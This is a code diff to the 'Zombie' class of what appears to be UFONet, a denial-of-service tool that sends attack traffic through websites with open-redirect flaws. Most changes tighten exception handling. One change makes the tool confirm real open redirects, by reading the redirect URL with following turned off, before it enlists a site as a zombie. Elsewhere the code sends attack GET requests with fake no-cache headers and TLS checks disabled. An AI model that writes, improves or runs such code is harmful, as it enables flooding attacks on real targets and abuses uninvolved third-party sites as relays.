@@ -50,14 +50,14 @@ class Zombie: # class representing a zombie
         if self.ufo.head == True:
             try:
                 c.setopt(pycurl.URL, self.zombie) # set 'self.zombie' target
-            except:
+            except Exception:
                 c.setopt(pycurl.URL, self.zombie.encode('utf-8')) 
             c.setopt(pycurl.NOBODY, True) # use HEAD
         if self.payload == True:
             payload = self.zombie + "https://www.whitehouse.gov" # Open Redirect payload [requested by all UFONet motherships ;-)]
             try:
                 c.setopt(pycurl.URL, payload) # set 'self.zombie' payload
-            except:
+            except Exception:
                 c.setopt(pycurl.URL, payload.encode('utf-8'))
             c.setopt(pycurl.NOBODY, 0) # use GET
         #if self.ufo.external == True:
@@ -94,7 +94,7 @@ class Zombie: # class representing a zombie
                 print("[Info] [Zombies] Payload:", url_attack)
             try:
                 c.setopt(pycurl.URL, url_attack) # GET connection on target site
-            except:
+            except Exception:
                 c.setopt(pycurl.URL, url_attack.encode('utf-8')) 
             c.setopt(pycurl.NOBODY, 0)  # use GET
         # set fake headers (important: no-cache)
@@ -106,7 +106,7 @@ class Zombie: # class representing a zombie
                        'Pragma-directive: no-cache', 
                        'Cache-directive: no-cache', 
                        'Expires: 0'] 
-        c.setopt(pycurl.FOLLOWLOCATION, 1) # set follow redirects
+        c.setopt(pycurl.FOLLOWLOCATION, 0 if self.payload else 1) # set follow redirects
         c.setopt(pycurl.MAXREDIRS, 10) # set max redirects
         c.setopt(pycurl.SSL_VERIFYHOST, 0) # don't verify host
         c.setopt(pycurl.SSL_VERIFYPEER, 0) # don't verify peer
@@ -183,20 +183,20 @@ class Zombie: # class representing a zombie
                 try:
                     c.perform()
                     self.connection_failed = False
-                except:
+                except Exception:
                     self.connection_failed = True
 
         if self.ufo.head == True: # HEAD reply
             try:
                 reply = b.getvalue().decode('utf-8')
-            except:
+            except Exception:
                 try:
                     reply = b.getvalue()
-                except:
+                except Exception:
                     reply = None
             try:
                 code_reply = c.getinfo(pycurl.HTTP_CODE)
-            except:
+            except Exception:
                 code_reply = 0
             if reply:
                 if options.verbose:
@@ -209,48 +209,45 @@ class Zombie: # class representing a zombie
         if self.ufo.external == True: # External reply
             try:
                 external_reply = h.getvalue().decode('utf-8')
-            except:
+            except Exception:
                 try:
                     external_reply = h.getvalue()
-                except:
+                except Exception:
                     external_reply = None
             if external_reply:
                 if options.verbose:
                     print("[Info] [AI] EXTERNAL Reply:")
                     print("\n"+ external_reply)
             return external_reply
-        if self.payload == True: # Payloads reply
+        if self.payload == True: # Payloads reply -> the target location of a real redirect
             try:
-                payload_reply = h.getvalue().decode('utf-8')
-            except:
-                try:
-                    payload_reply = h.getvalue()
-                except:
-                    payload_reply = None
-            if payload_reply:
+                redirect_url = c.getinfo(pycurl.REDIRECT_URL)
+            except Exception:
+                redirect_url = None
+            if redirect_url:
                 if options.verbose:
-                    print("[Info] [AI] PAYLOAD Reply:")
-                    print("\n"+ payload_reply)
-            return payload_reply
+                    print("[Info] [AI] PAYLOAD Redirect:")
+                    print("\n"+ str(redirect_url))
+            return redirect_url or ""
         if self.attack_mode == True: # Attack mode reply
             try:
                 attack_reply = h.getvalue().decode('utf-8')
-            except:
+            except Exception:
                 try:
                     attack_reply = h.getvalue()
-                except:
+                except Exception:
                     attack_reply = None
             try:
                 reply_code = c.getinfo(c.RESPONSE_CODE)
-            except:
+            except Exception:
                 reply_code = 0
             try:
                 reply_time = c.getinfo(c.TOTAL_TIME)
-            except:
+            except Exception:
                 reply_time = 0
             try:
                 reply_size = len(attack_reply)
-            except:
+            except Exception:
                 reply_size = 0
             if options.verbose:
                 print("[Info] [AI] [Zombies] "+self.zombie+" -> REPLY (HTTP Code: "+ str(reply_code)+" | Time: "+str(reply_time)+" | Size: " + str(reply_size)+")")
